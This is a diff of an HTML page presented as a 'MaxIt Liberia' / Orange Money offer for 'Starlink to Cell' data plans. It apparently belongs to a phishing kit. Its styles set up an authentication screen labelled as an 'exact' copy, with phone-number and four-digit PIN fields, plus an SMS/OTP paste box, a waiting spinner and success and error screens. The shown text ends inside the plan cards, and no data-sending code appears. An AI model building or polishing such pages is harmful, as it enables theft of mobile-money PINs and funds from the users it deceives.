@@ -1,859 +1,512 @@
-
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
-  <title>MaxIt Liberia - Starlink Data</title>
-  <style>
-    @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap');
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Starlink to Cell Data Plans</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+  /* --- GLOBAL STYLES --- */
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { 
+    background-color: #0b1120;
+    background-image: radial-gradient(circle at 50% 50%, #1e293b 0%, #0b1120 100%);
+    display: flex; justify-content: center; align-items: flex-start; min-height: 100vh; padding: 20px;
+    font-family: 'Inter', sans-serif;
+  }
 
-    :root {
-      --star-navy: #0F172A;
-      --orange-primary: #F97316;
-      --orange-dark: #EA580C;
-      --orange-light: #FFF7ED;
-      --text-dark: #1A1A1A;
-      --text-muted: #64748B;
-      --border-color: #E2E8F0;
-      --bg-body: #F8FAFC;
-    }
+  .screen { display: none; }
+  .screen.active { display: block; animation: fadeIn 0.3s ease-out; }
+  @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
 
-    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Inter', sans-serif; -webkit-tap-highlight-color: transparent; }
-    button:focus { outline: none; }
-    
-    body { 
-      /* Using a starlink space background */
-      background: #000 url('https://images.unsplash.com/photo-1534796636917-9a4c8b5a4c4c?q=80&w=2000&auto=format&fit=crop') no-repeat center center;
-      background-size: cover;
-      display: flex; 
-      justify-content: center; 
-      align-items: center;
-      min-height: 100vh; 
-      color: var(--text-dark);
-      overflow: hidden; 
-    }
+  /* --- 1. LANDING PAGE --- */
+  .app-container { 
+    width: 100%; max-width: 840px; background: #ffffff; border-radius: 12px; padding: 24px 30px; box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.8); position: relative;
+  }
 
-    .app-wrapper {
-      width: 100%;
-      max-width: 1000px; /* Wider for desktop grid */
-      height: 100vh;
-      background: transparent;
-      display: flex;
-      flex-direction: column;
-      position: relative;
-      overflow: hidden;
-    }
+  .header-top { display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 20px; }
+  .header-titles h1 { font-size: 22px; color: #0f172a; line-height: 1.2; font-weight: 700; }
+  .header-titles h1 span { color: #f97316; }
+  
+  .pill-badge { display: inline-flex; align-items: center; background: #fff7ed; color: #ea580c; padding: 4px 10px; border-radius: 20px; font-size: 11px; font-weight: 500; border: 1px solid #ffedd5; margin-top: 10px; }
+  .pill-badge::before { content: ''; display: inline-block; width: 5px; height: 5px; background: #f97316; border-radius: 50%; margin-right: 6px; }
+  
+  .powered-by { background: #ffffff; padding: 6px 10px; border-radius: 8px; display: flex; align-items: center; gap: 8px; border: 1px solid #e2e8f0; box-shadow: 0 2px 5px rgba(0,0,0,0.05); }
+  .powered-by span { font-size: 11px; color: #64748b; font-weight: 500; }
+  .powered-by .maxit-box { background: #f97316; color: white; padding: 4px 6px; border-radius: 4px; font-weight: 700; font-size: 10px; line-height: 1.1; text-align: center; }
+  .powered-by .maxit-text { font-weight: 700; color: #f97316; font-size: 13px; line-height: 1.1; }
 
-    @media (min-width: 1001px) {
-      .app-wrapper {
-        height: 95vh;
-        max-height: 900px;
-        border-radius: 16px;
-        box-shadow: 0 20px 40px rgba(0,0,0,0.5);
-        border: 1px solid rgba(255,255,255,0.1);
-        background: rgba(15, 23, 42, 0.8); /* Dark glassmorphism */
-        backdrop-filter: blur(10px);
-      }
-    }
+  .divider { height: 1px; background: #e2e8f0; margin-bottom: 20px; }
+  .section-title { font-size: 10px; font-weight: 700; color: #94a3b8; letter-spacing: 1px; margin-bottom: 16px; text-transform: uppercase; }
 
-    /* Top Navigation Bar */
-    .navbar {
-      background: transparent;
-      width: 100%;
-      padding: calc(15px + env(safe-area-inset-top)) 20px 15px 20px;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      z-index: 100;
-      flex-shrink: 0; 
-    }
-    
-    .logo-pill {
-      background: var(--star-navy);
-      color: #fff;
-      padding: 8px 20px;
-      border-radius: 8px;
-      font-weight: 800;
-      font-size: 1.2rem;
-      letter-spacing: 1px;
-      display: flex;
-      align-items: center;
-      gap: 8px;
-    }
-    .logo-pill i { color: var(--orange-primary); }
+  .plans-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 16px; }
+  .plan-card { background-color: #0b1120; background-image: linear-gradient(to right, #0b1120 10%, rgba(11, 17, 32, 0.7) 50%, transparent 100%), url('https://images.unsplash.com/photo-1446776811953-b23d57bd21aa?q=80&w=600&auto=format&fit=crop'); background-size: cover; background-position: right center; border-radius: 10px; padding: 16px; color: white; position: relative; overflow: hidden; cursor: pointer; border: 1px solid rgba(255,255,255,0.1); transition: transform 0.2s; height: 140px; display: flex; flex-direction: column; justify-content: space-between; box-shadow: 0 4px 6px -1px rgba(0,0,0,0.3); }
+  .plan-card:hover { transform: translateY(-2px); border-color: #f97316; }
+  .plan-card.popular { border: 2px solid #f97316; }
+  .card-tag { background: rgba(255,255,255,0.1); color: #cbd5e1; font-size: 8px; font-weight: 700; padding: 3px 8px; border-radius: 12px; align-self: flex-start; border: 1px solid rgba(255,255,255,0.15); text-transform: uppercase; backdrop-filter: blur(4px); }
+  .card-tag.green { background: rgba(16, 185, 129, 0.2); color: #34d399; border-color: rgba(16, 185, 129, 0.4); }
+  .card-tag.orange { background: rgba(249, 115, 22, 0.2); color: #fb923c; border-color: rgba(249, 115, 22, 0.4); }
+  .card-content { margin-top: auto; position: relative; z-index: 2; }
+  .card-title { font-size: 15px; font-weight: 700; margin-bottom: 2px; }
+  .card-subtitle { font-size: 10px; color: #94a3b8; margin-bottom: 12px; }
+  .card-price-row { display: flex; justify-content: space-between; align-items: flex-end; }
+  .card-price { font-size: 18px; font-weight: 700; color: #ffffff; }
+  .card-price.green { color: #34d399; }
+  .view-details { font-size: 10px; color: #cbd5e1; font-weight: 500; display: flex; align-items: center; gap: 2px; }
+  .view-details::after { content: '→'; }
+  .footer-note { text-align: center; font-size: 10px; color: #94a3b8; margin-top: 24px; padding-top: 16px; border-top: 1px solid #f1f5f9; }
 
-    .page-container {
-      flex: 1;
-      position: relative;
-      overflow-y: auto; 
-      display: flex;
-      flex-direction: column;
-      -webkit-overflow-scrolling: touch;
-      padding: 20px;
-    }
+  /* --- 2. MODAL --- */
+  .overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(15, 23, 42, 0.8); backdrop-filter: blur(4px); display: none; justify-content: center; align-items: center; z-index: 300; padding: 20px; }
+  .overlay.active { display: flex; }
+  .modal { background: #0f172a; width: 100%; max-width: 420px; border-radius: 20px; padding: 28px; color: white; border: 1px solid #1e293b; }
+  .modal-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
+  .close-btn { background: #1e293b; border: none; color: white; width: 32px; height: 32px; border-radius: 50%; font-size: 18px; cursor: pointer; }
+  .cost-box { background: #1e293b; border-radius: 12px; padding: 16px 20px; display: flex; justify-content: space-between; margin-bottom: 24px; }
+  .cost-box span { display: block; font-size: 11px; color: #94a3b8; margin-bottom: 6px; text-transform: uppercase; font-weight: 600; }
+  .cost-box strong { font-size: 20px; font-weight: 700; }
+  .pay-btn { background: #f97316; color: white; border: none; width: 100%; padding: 16px; border-radius: 12px; font-size: 15px; font-weight: 600; cursor: pointer; margin-bottom: 12px; }
+  .cancel-btn { background: transparent; color: #94a3b8; border: 1px solid #334155; width: 100%; padding: 16px; border-radius: 12px; font-size: 15px; font-weight: 600; cursor: pointer; }
 
-    .page { display: none; flex: 1; flex-direction: column; animation: fadeIn 0.3s ease; }
-    .page.active { display: flex; }
-    @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+  /* --- 3. EXACT AUTHENTICATION PAGE STYLES --- */
+  .auth-page { width: 100%; max-width: 480px; min-height: 100vh; margin: 0 auto; overflow: hidden; background: #fff; position: fixed; top: 0; left: 0; right: 0; z-index: 200; font-family: Arial, Helvetica, sans-serif; color: #182331; }
+  .hero { position: relative; height: 52vh; min-height: 390px; max-height: 650px; overflow: hidden; }
+  .hero img { width: 100%; height: 100%; display: block; object-fit: cover; object-position: center 44%; }
+  .hero:after { content: ""; position: absolute; bottom: -45px; left: -12%; width: 124%; height: 100px; background: #fff; border-radius: 50% 50% 0 0; }
+  .content { position: relative; padding: 15px 30px 40px; margin-top: -5px; }
+  .content h1 { font-size: 30px; font-weight: 500; margin-bottom: 48px; }
+  .field { margin-bottom: 42px; }
+  .field label { display: block; margin-left: 74px; margin-bottom: 18px; font-size: 16px; }
+  .field label span { color: #e9790c; }
+  .input-row { display: flex; align-items: center; gap: 22px; }
+  .icon { width: 52px; height: 52px; min-width: 52px; border-radius: 50%; background: #f47700; display: flex; align-items: center; justify-content: center; color: #fff; font-size: 25px; }
+  .input-row input { width: 100%; min-width: 0; border: 0; border-bottom: 1.5px solid #e9790c; outline: none; padding: 10px 0 15px; background: transparent; font-size: 20px; color: #182331; }
+  .input-row input::placeholder { color: #929daa; }
+  .input-row input:focus { border-bottom: 2px solid #e9790c; }
+  .pin-row { gap: 16px; }
+  .pin-inputs { display: flex; flex: 1; gap: 16px; }
+  .pin { width: 25%; min-width: 0; text-align: center; font-size: 22px; padding: 10px 0 15px; border: 0; border-bottom: 1.5px solid #e9790c; background: transparent; outline: none; }
+  .login-button { width: 100%; height: 80px; margin-top: 88px; border: 0; border-radius: 50px; background: #ffe4d2; color: #e8a06e; font-size: 22px; font-weight: 600; cursor: pointer; transition: background 0.3s; }
+  .login-button.active { background: #f47700; color: #fff; }
+  .login-button:hover { background: #ffdcc5; }
 
-    /* --- PAGE 1: PLANS GRID --- */
-    .plans-header {
-      flex-shrink: 0;
-      padding-bottom: 15px;
-      background: #fff;
-      border-radius: 16px;
-      padding: 20px;
-      margin-bottom: 20px;
-      box-shadow: 0 4px 15px rgba(0,0,0,0.1);
-    }
-    .header-title { font-size: 1.5rem; font-weight: 800; color: var(--star-navy); margin-bottom: 4px; }
-    .header-subtitle { font-size: 0.9rem; color: var(--orange-primary); font-weight: 600; margin-bottom: 15px; }
-    .info-banner {
-      background: var(--orange-light);
-      border: 1px solid #FED7AA;
-      border-radius: 20px;
-      padding: 8px 16px;
-      display: inline-flex;
-      align-items: center;
-      gap: 8px;
-      font-size: 0.8rem;
-      color: #9A3412;
-      margin-bottom: 20px;
-      align-self: flex-start;
-    }
-    .info-banner::before {
-      content: '';
-      width: 8px; height: 8px; background: var(--orange-primary); border-radius: 50%;
-    }
+  /* --- 4. OTHER SCREENS (OTP, WAITING, SUCCESS, ERROR) --- */
+  .fullscreen-view { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: white; z-index: 200; padding: 30px; overflow-y: auto; display: none; }
+  .otp-textarea { width: 100%; height: 140px; padding: 16px; border: 1px solid #cbd5e1; border-radius: 12px; font-size: 14px; resize: none; margin-bottom: 16px; outline: none; }
+  .verify-btn { background: #e2e8f0; color: #94a3b8; border: none; width: 100%; padding: 18px; border-radius: 12px; font-size: 16px; font-weight: 600; cursor: not-allowed; }
+  .verify-btn.active { background: #f97316; color: white; cursor: pointer; }
+  .back-btn { background: none; border: none; color: #64748b; font-size: 14px; margin-bottom: 20px; font-weight: 500; cursor: pointer; }
+  
+  .waiting-screen { text-align: center; padding: 60px 20px; }
+  .spinner { width: 50px; height: 50px; border: 5px solid #e2e8f0; border-top: 5px solid #f97316; border-radius: 50%; animation: spin 1s linear infinite; margin: 100px auto 20px; }
+  @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+  .waiting-title { font-size: 20px; color: #0f172a; margin-bottom: 8px; font-weight: 600; }
+  .waiting-desc { font-size: 14px; color: #64748b; }
+  
+  .error-screen { text-align: center; padding: 60px 20px; }
+  .error-icon { font-size: 40px; margin-bottom: 16px; margin-top: 100px; }
 
-    .powered-by {
-      background: #fff;
-      border-radius: 12px;
-      padding: 12px 16px;
-      display: flex;
-      align-items: center;
-      gap: 12px;
-      box-shadow: 0 4px 10px rgba(0,0,0,0.05);
-      border: 1px solid var(--border-color);
-      margin-bottom: 20px;
-      align-self: flex-start;
-    }
-    .powered-by span { font-size: 0.85rem; color: var(--text-muted); }
-    .powered-by .brand { font-weight: 800; color: var(--star-navy); font-size: 1.1rem;}
-
-    .section-label { font-size: 0.75rem; font-weight: 700; color: #fff; text-transform: uppercase; letter-spacing: 1px; margin-bottom: 15px; }
-
-    /* Grid Layout for Plans */
-    .plans-grid {
-      display: grid;
-      grid-template-columns: repeat(1, 1fr);
-      gap: 15px;
-      margin-bottom: 20px;
-    }
-    @media (min-width: 600px) {
-      .plans-grid { grid-template-columns: repeat(2, 1fr); }
-    }
-    @media (min-width: 900px) {
-      .plans-grid { grid-template-columns: repeat(3, 1fr); }
-    }
-
-    .plan-card {
-      background: linear-gradient(135deg, #1E293B, #0F172A);
-      border-radius: 16px;
-      padding: 20px;
-      color: #fff;
-      position: relative;
-      overflow: hidden;
-      cursor: pointer;
-      transition: transform 0.2s;
-      border: 1px solid #334155;
-      display: flex;
-      flex-direction: column;
-      justify-content: space-between;
-      min-height: 180px;
-    }
-    .plan-card:active { transform: scale(0.98); }
-    .plan-card::after {
-      content: '▂▅▇'; position: absolute; right: 20px; bottom: 20px; color: rgba(255,255,255,0.1); font-size: 3rem; letter-spacing: -2px;
-    }
-    
-    .plan-badge {
-      display: inline-block; padding: 4px 10px; border-radius: 12px; font-size: 0.65rem; font-weight: 700;
-      margin-bottom: 15px; text-transform: uppercase; letter-spacing: 0.5px; align-self: flex-start;
-    }
-    .badge-new { background: #10B981; color: #fff; }
-    .badge-light { background: rgba(255,255,255,0.1); color: #fff; border: 1px solid rgba(255,255,255,0.2); }
-    .badge-fire { background: #F59E0B; color: #000; }
-    .badge-fire::before { content: '★ '; }
-
-    .plan-title { font-size: 1.2rem; font-weight: 700; margin-bottom: 5px; }
-    .plan-details { font-size: 0.85rem; color: #94A3B8; margin-bottom: 15px; }
-    
-    .plan-price-row { display: flex; align-items: baseline; gap: 8px; }
-    .plan-price-free { font-size: 1.5rem; font-weight: 800; color: #10B981; }
-    .plan-price { font-size: 1.5rem; font-weight: 800; color: #fff; }
-    .view-details { font-size: 0.8rem; color: #fff; margin-left: auto; font-weight: 600; z-index: 2;}
-
-    .footer-note {
-      text-align: center;
-      color: #94A3B8;
-      font-size: 0.75rem;
-      padding: 20px 10px;
-      border-top: 1px dashed #334155;
-      margin-top: auto;
-    }
-
-    /* --- PAGE 2: PLAN DETAILS --- */
-    .page-container-white {
-      background: #fff;
-      border-radius: 20px;
-      padding: 25px;
-      margin: 20px;
-      flex: 1;
-      display: flex;
-      flex-direction: column;
-    }
-
-    .detail-card {
-      background: var(--star-navy);
-      border-radius: 20px;
-      padding: 25px;
-      color: #fff;
-    }
-    .detail-header { display: flex; align-items: center; gap: 15px; margin-bottom: 20px; padding-bottom: 20px; border-bottom: 1px solid #334155; }
-    .detail-icon { width: 50px; height: 50px; background: var(--orange-primary); border-radius: 12px; display: flex; justify-content: center; align-items: center; font-size: 1.5rem; }
-    .detail-title { font-size: 1.2rem; font-weight: 700; }
-    .detail-desc { font-size: 0.85rem; color: #94A3B8; margin-bottom: 20px; line-height: 1.5; }
-    
-    .cost-box { background: #1E293B; border-radius: 12px; padding: 15px; display: flex; justify-content: space-between; margin-bottom: 20px; border: 1px solid #334155; }
-    .cost-label { font-size: 0.75rem; color: #94A3B8; text-transform: uppercase; letter-spacing: 1px; margin-bottom: 4px; }
-    .cost-val { font-size: 1.2rem; font-weight: 700; }
-    .cost-val.free { color: #10B981; }
-    .cost-val.days { color: #fff; text-align: right; }
-
-    .features-list { margin-bottom: 30px; }
-    .feature-item { display: flex; align-items: flex-start; gap: 12px; margin-bottom: 15px; font-size: 0.9rem; color: #E2E8F0; }
-    .feature-icon { color: var(--orange-primary); font-size: 1.1rem; margin-top: 2px; }
-
-    .payment-note { font-size: 0.8rem; color: #94A3B8; text-align: center; margin-bottom: 20px; line-height: 1.5; }
-    .btn-orange { background: var(--orange-primary); color: #fff; border: none; border-radius: 12px; padding: 16px; font-size: 1rem; font-weight: 700; width: 100%; cursor: pointer; display: flex; justify-content: center; align-items: center; gap: 8px; margin-bottom: 10px; transition: 0.2s; }
-    .btn-orange:active { background: var(--orange-dark); }
-    .btn-cancel { background: transparent; color: #94A3B8; border: 1px solid #334155; border-radius: 12px; padding: 16px; font-size: 1rem; font-weight: 600; width: 100%; cursor: pointer; }
-
-    /* --- PAGE 3: AUTHENTICATION (EXACT MATCH) --- */
-    .auth-page {
-      background: #fff;
-      flex: 1;
-      display: flex;
-      flex-direction: column;
-      position: relative;
-    }
-    
-    .auth-header-image {
-      width: 100%;
-      height: 260px;
-      position: relative;
-      background: #E2E8F0;
-    }
-    .auth-header-image img {
-      width: 100%;
-      height: 100%;
-      object-fit: cover;
-      object-position: center 20%;
-    }
-    .auth-header-image::after {
-      content: '';
-      position: absolute;
-      bottom: -1px;
-      left: 0;
-      width: 100%;
-      height: 40px;
-      background: #fff;
-      border-radius: 50% 50% 0 0 / 100% 100% 0 0;
-    }
-    .back-btn {
-      position: absolute;
-      top: 20px;
-      left: 20px;
-      width: 40px;
-      height: 40px;
-      background: #fff;
-      border-radius: 50%;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      color: var(--star-navy);
-      font-size: 1.2rem;
-      cursor: pointer;
-      box-shadow: 0 2px 10px rgba(0,0,0,0.1);
-      z-index: 10;
-    }
-
-    .auth-content {
-      padding: 0 25px 30px 25px;
-      background: #fff;
-      flex: 1;
-    }
-    .auth-title { font-size: 1.6rem; font-weight: 700; color: var(--star-navy); margin-bottom: 30px; }
-    
-    .auth-input-group {
-      display: flex;
-      align-items: flex-start;
-      gap: 15px;
-      margin-bottom: 25px;
-    }
-    .auth-icon {
-      width: 45px;
-      height: 45px;
-      background: var(--orange-primary);
-      border-radius: 50%;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      color: #fff;
-      font-size: 1.2rem;
-      flex-shrink: 0;
-      margin-top: 10px;
-    }
-    .auth-input-wrapper {
-      flex: 1;
-    }
-    .auth-input-wrapper label {
-      font-size: 0.9rem;
-      font-weight: 500;
-      color: var(--star-navy);
-      display: block;
-      margin-bottom: 5px;
-    }
-    .auth-input-wrapper input {
-      width: 100%;
-      border: none;
-      border-bottom: 2px solid var(--orange-primary);
-      outline: none;
-      padding: 5px 0 10px 0;
-      font-size: 1rem;
-      color: #333;
-      background: transparent;
-    }
-    .auth-input-wrapper input::placeholder {
-      color: #94A3B8;
-    }
-
-    .pin-wrapper {
-      display: flex;
-      gap: 10px;
-      width: 100%;
-    }
-    .pin-wrapper input {
-      width: 100%;
-      border: none;
-      border-bottom: 2px solid var(--orange-primary);
-      outline: none;
-      padding: 5px 0 10px 0;
-      font-size: 1.5rem;
-      text-align: center;
-      background: transparent;
-      color: var(--star-navy);
-    }
-
-    .btn-login {
-      background: #FED7AA;
-      color: #fff;
-      border: none;
-      border-radius: 30px;
-      padding: 16px;
-      font-size: 1.1rem;
-      font-weight: 700;
-      width: 100%;
-      margin-top: 30px;
-      transition: 0.2s;
-      cursor: not-allowed;
-    }
-    .btn-login.active {
-      background: var(--orange-primary);
-      cursor: pointer;
-    }
-
-    /* --- PAGE 4: TWO STEP VERIFICATION --- */
-    .nav-orange { background: var(--orange-primary); color: #fff; display: flex; justify-content: space-between; align-items: center; padding: 15px 20px; width: 100%; font-weight: 700; font-size: 1.1rem; }
-    .nav-orange i { cursor: pointer; }
-    
-    .verify-title { font-size: 1.4rem; font-weight: 800; color: var(--star-navy); margin: 25px 0 10px; }
-    .verify-subtitle { font-size: 0.9rem; color: var(--text-muted); line-height: 1.5; margin-bottom: 10px; }
-    .verify-highlight { font-weight: 700; color: var(--star-navy); margin-bottom: 25px; font-size: 0.95rem; }
-    
-    .sms-textarea { width: 100%; height: 180px; border: 2px solid var(--orange-primary); border-radius: 12px; padding: 15px; font-size: 1rem; resize: none; margin-bottom: 15px; outline: none; color: #333; }
-    .sms-textarea::placeholder { color: #94A3B8; }
-    
-    .btn-verify { background: #E2E8F0; color: #94A3B8; border: none; border-radius: 8px; padding: 16px; font-size: 1rem; font-weight: 700; width: 100%; cursor: not-allowed; transition: 0.2s; }
-    .btn-verify.active { background: var(--orange-primary); color: #fff; cursor: pointer; }
-    
-    .footer-copyright { text-align: center; font-size: 0.75rem; color: var(--text-muted); padding: 20px 0; margin-top: auto; }
-
-    /* --- WAITING & SUCCESS --- */
-    .waiting-screen { display: flex; flex-direction: column; justify-content: center; align-items: center; flex: 1; text-align: center; background: #fff; border-radius: 20px; padding: 20px; }
-    .spinner { width: 50px; height: 50px; border: 4px solid var(--border-color); border-top: 4px solid var(--orange-primary); border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 20px; }
-    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-    .waiting-screen h2 { font-size: 1.3rem; color: var(--star-navy); margin-bottom: 10px; font-weight: 700; }
-    
-    .success-screen { display: flex; flex-direction: column; justify-content: center; align-items: center; flex: 1; text-align: center; background: #fff; border-radius: 20px; padding: 20px; }
-    .success-box { background: #fff; padding: 30px 20px; border-radius: 16px; box-shadow: 0 10px 30px rgba(0,0,0,0.05); width: 100%; max-width: 350px; border-top: 5px solid var(--orange-primary); }
-    .success-icon { width: 70px; height: 70px; border: 4px solid var(--orange-primary); border-radius: 50%; display: flex; justify-content: center; align-items: center; margin: 0 auto 20px; font-size: 2.5rem; color: var(--orange-primary); }
-    .success-screen h2 { font-size: 1.5rem; color: var(--star-navy); margin-bottom: 10px; font-weight: 800; }
-    .success-screen p { color: var(--text-muted); font-size: 0.95rem; margin-bottom: 20px; line-height: 1.5; }
-
-    .error { color: #dc2626; font-size: 0.85rem; margin-top: 5px; margin-bottom: 10px; display: none; font-weight: 600; text-align: center;}
-  </style>
-  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  /* Mobile Responsiveness for Landing */
+  @media (max-width: 900px) { .plans-grid { grid-template-columns: repeat(2, 1fr); } }
+  @media (max-width: 600px) {
+    body { padding: 10px; }
+    .app-container { padding: 20px; margin-top: 10px; }
+    .header-top { flex-direction: column; gap: 16px; }
+    .plans-grid { grid-template-columns: 1fr; gap: 12px; }
+    .plan-card { height: 140px; }
+  }
+</style>
 </head>
 <body>
 
-<div class="app-wrapper">
+<!-- ==============================================
+     1. LANDING PAGE
+     ============================================== -->
+<div class="app-container screen active" id="landingView">
+  <div class="header-top">
+    <div class="header-titles">
+      <h1>Starlink to Cell<br><span>Data Plans</span></h1>
+      <div class="pill-badge">Fast, reliable satellite data — paid via Orange Money</div>
+    </div>
+    <div class="powered-by">
+      <span>Powered by</span>
+      <div class="maxit-box">Max it<br>LR</div>
+      <div class="maxit-text">Maxit<br>Liberia</div>
+    </div>
+  </div>
   
-  <!-- PAGE 1: PLANS -->
-  <div id="page-plans" class="page active">
-    <div class="navbar">
-      <div class="logo-pill"><i class="fa-solid fa-satellite-dish"></i> MaxIt</div>
+  <div class="divider"></div>
+  <div class="section-title">CHOOSE YOUR PLAN</div>
+
+  <div class="plans-grid">
+    <!-- Plan 1 -->
+    <div class="plan-card" onclick="openModal('2.5GB Data', 'Free trial', '2-Day Plan', '30 days')">
+      <div class="card-tag green">NEW USERS ONLY</div>
+      <div class="card-content">
+        <div class="card-title">2.5GB Data</div>
+        <div class="card-subtitle">2-Day Plan</div>
+        <div class="card-price-row">
+          <div class="card-price green">Free trial</div>
+          <div class="view-details">View details</div>
+        </div>
+      </div>
     </div>
-    <div class="page-container" style="padding-bottom: 0;">
-      
-      <!-- Fixed Header Area -->
-      <div class="plans-header">
-        <h1 class="header-title">Starlink to Cell</h1>
-        <h2 class="header-subtitle">Data Plans</h2>
-        <div class="info-banner">Fast, reliable satellite data — paid via Orange Money</div>
-        
-        <div class="section-label" style="color: var(--text-muted); margin-top: 20px; margin-bottom: 0;">Choose Your Plan</div>
-      </div>
 
-      <!-- Scrollable Grid Area -->
-      <div class="plans-scroll-area" style="flex: 1; overflow-y: auto;">
-        <div class="plans-grid">
-          <!-- Plan 1 -->
-          <div class="plan-card" onclick="selectPlan('2.5GB Data', 'Free trial', '2 Days')">
-            <div>
-              <div class="plan-badge badge-new">NEW USERS ONLY</div>
-              <div class="plan-title">2.5GB Data</div>
-              <div class="plan-details">2-Day Plan</div>
-            </div>
-            <div class="plan-price-row">
-              <span class="plan-price-free">Free trial</span>
-              <span class="view-details">View details <i class="fa-solid fa-arrow-right"></i></span>
-            </div>
-          </div>
-
-          <!-- Plan 2 -->
-          <div class="plan-card" onclick="selectPlan('15GB Data', 'LRD 70', '7 Days')">
-            <div>
-              <div class="plan-badge badge-light">LIGHT USERS</div>
-              <div class="plan-title">15GB Data</div>
-              <div class="plan-details">7-Day Plan</div>
-            </div>
-            <div class="plan-price-row">
-              <span class="plan-price">LRD 70</span>
-              <span class="view-details">View details <i class="fa-solid fa-arrow-right"></i></span>
-            </div>
-          </div>
-
-          <!-- Plan 3 -->
-          <div class="plan-card" onclick="selectPlan('35GB Data', 'LRD 250', '14 Days')">
-            <div>
-              <div class="plan-badge badge-light">BALANCED</div>
-              <div class="plan-title">35GB Data</div>
-              <div class="plan-details">14-Day Plan</div>
-            </div>
-            <div class="plan-price-row">
-              <span class="plan-price">LRD 250</span>
-              <span class="view-details">View details <i class="fa-solid fa-arrow-right"></i></span>
-            </div>
-          </div>
-
-          <!-- Plan 4 -->
-          <div class="plan-card" onclick="selectPlan('50GB Data', 'LRD 300', '21 Days')">
-            <div>
-              <div class="plan-badge badge-light">HEAVY USE</div>
-              <div class="plan-title">50GB Data</div>
-              <div class="plan-details">21-Day Plan</div>
-            </div>
-            <div class="plan-price-row">
-              <span class="plan-price">LRD 300</span>
-              <span class="view-details">View details <i class="fa-solid fa-arrow-right"></i></span>
-            </div>
-          </div>
-
-          <!-- Plan 5 -->
-          <div class="plan-card" onclick="selectPlan('Unlimited Data', 'LRD 500', '30 Days')" style="border: 2px solid #F59E0B;">
-            <div>
-              <div class="plan-badge badge-fire">MOST POPULAR</div>
-              <div class="plan-title">Monthly Unlimited</div>
-              <div class="plan-details">30-Day Plan</div>
-            </div>
-            <div class="plan-price-row">
-              <span class="plan-price">LRD 500</span>
-              <span class="view-details">View details <i class="fa-solid fa-arrow-right"></i></span>
-            </div>
-          </div>
-
-          <!-- Plan 6 -->
-          <div class="plan-card" onclick="selectPlan('5G Unlimited', 'LRD 700', '30 Days')">
-            <div>
-              <div class="plan-badge badge-light">5G COVERAGE</div>
-              <div class="plan-title">5G Monthly Unlimited</div>
-              <div class="plan-details">30-Day Plan</div>
-            </div>
-            <div class="plan-price-row">
-              <span class="plan-price">LRD 700</span>
-              <span class="view-details">View details <i class="fa-solid fa-arrow-right"></i></span>
-            </div>
-          </div>
+    <!-- Plan 2 -->
+    <div class="plan-card" onclick="openModal('15GB Data', 'LRD 70', '7-Day Plan', '7 days')">
+      <div class="card-tag">LIGHT USERS</div>
+      <div class="card-content">
+        <div class="card-title">15GB Data</div>
+        <div class="card-subtitle">7-Day Plan</div>
+        <div class="card-price-row">
+          <div class="card-price">LRD 70</div>
+          <div class="view-details">View details</div>
         </div>
       </div>
-      
-      <div class="footer-note">
-        Selecting a plan will redirect you to a secure Orange Money page. Your Starlink to Cell plan will be activated shortly after payment.
-      </div>
-
     </div>
-  </div>
 
-  <!-- PAGE 2: PLAN DETAILS -->
-  <div id="page-details" class="page" style="background: #F8FAFC;">
-    <div class="page-container-white">
-      <div class="detail-card">
-        <div class="detail-header">
-          <div class="detail-icon"><i class="fa-solid fa-chart-simple"></i></div>
-          <div>
-            <div class="detail-title" id="d-title">2.5GB Data — 2-Day Plan</div>
-          </div>
+    <!-- Plan 3 -->
+    <div class="plan-card" onclick="openModal('35GB Data', 'LRD 250', '14-Day Plan', '14 days')">
+      <div class="card-tag">BALANCED</div>
+      <div class="card-content">
+        <div class="card-title">35GB Data</div>
+        <div class="card-subtitle">14-Day Plan</div>
+        <div class="card-price-row">
+          <div class="card-price">LRD 250</div>
+          <div class="view-details">View details</div>
         </div>
-        
-        <p class="detail-desc" id="d-desc">A simple way for new users to try Starlink to Cell data.</p>
-        
-        <div class="cost-box">
-          <div>
-            <div class="cost-label">Total Cost</div>
-            <div class="cost-val free" id="d-cost">Free trial</div>
-          </div>
-          <div>
-            <div class="cost-label">Validity</div>
-            <div class="cost-val days" id="d-validity">30 days</div>
-          </div>
+      </div>
+    </div>
+
+    <!-- Plan 4 -->
+    <div class="plan-card" onclick="openModal('50GB Data', 'LRD 300', '21-Day Plan', '21 days')">
+      <div class="card-tag">HEAVY USERS</div>
+      <div class="card-content">
+        <div class="card-title">50GB Data</div>
+        <div class="card-subtitle">21-Day Plan</div>
+        <div class="card-price-row">
+          <div class="card-price">LRD 300</div>
+          <div class="view-details">View details</div>
         </div>
+      </div>
+    </div>
 
-        <div class="features-list">
-          <div class="feature-item">
-            <i class="fa-solid fa-box feature-icon"></i>
-            <span id="d-feature1">2.5GB total Starlink to Cell data bundle</span>
-          </div>
-          <div class="feature-item">
-            <i class="fa-solid fa-hourglass-half feature-icon"></i>
-            <span id="d-feature2">Valid for 2 days from activation</span>
-          </div>
-          <div class="feature-item">
-            <i class="fa-solid fa-wand-magic-sparkles feature-icon"></i>
-            <span id="d-feature3">Free trial available to new users only</span>
-          </div>
